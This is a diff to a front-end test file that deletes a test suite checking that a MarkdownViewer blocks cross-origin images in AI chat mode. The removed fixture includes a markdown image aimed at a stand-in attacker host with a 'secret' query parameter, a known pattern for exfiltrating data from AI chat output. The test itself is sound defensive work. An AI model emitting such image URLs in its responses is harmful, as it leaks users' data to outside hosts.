@@ -100,28 +100,6 @@ describe('MarkdownViewer publicMode', () => {
   })
 })
 
-describe('MarkdownViewer allowExternalImages', () => {
-  const content = '![leak](https://evil.example/x.png?d=secret) ![ok](/api/media/file/a.png)'
-
-  it('keeps external images by default (regular wiki pages)', async () => {
-    const { container } = renderViewer({ content })
-    await waitFor(() => {
-      expect(container.querySelectorAll('img')).toHaveLength(2)
-    })
-  })
-
-  it('replaces cross-origin images with text when disabled (AI chat)', async () => {
-    const { container } = renderViewer({ content, allowExternalImages: false })
-    await waitFor(() => {
-      const imgs = container.querySelectorAll('img')
-      expect(imgs).toHaveLength(1)
-      expect(imgs[0].getAttribute('src')).toBe('/api/media/file/a.png')
-    })
-    expect(container.innerHTML).not.toContain('evil.example')
-    expect(container.querySelector('.external-image-blocked').textContent).toContain('leak')
-  })
-})
-
 describe('MarkdownViewer code blocks', () => {
   it('colours a fenced code block by token with the theme\'s code inks', async () => {
     const { container } = renderViewer({ content: '```python\ndef hello():\n    return 1\n```' })
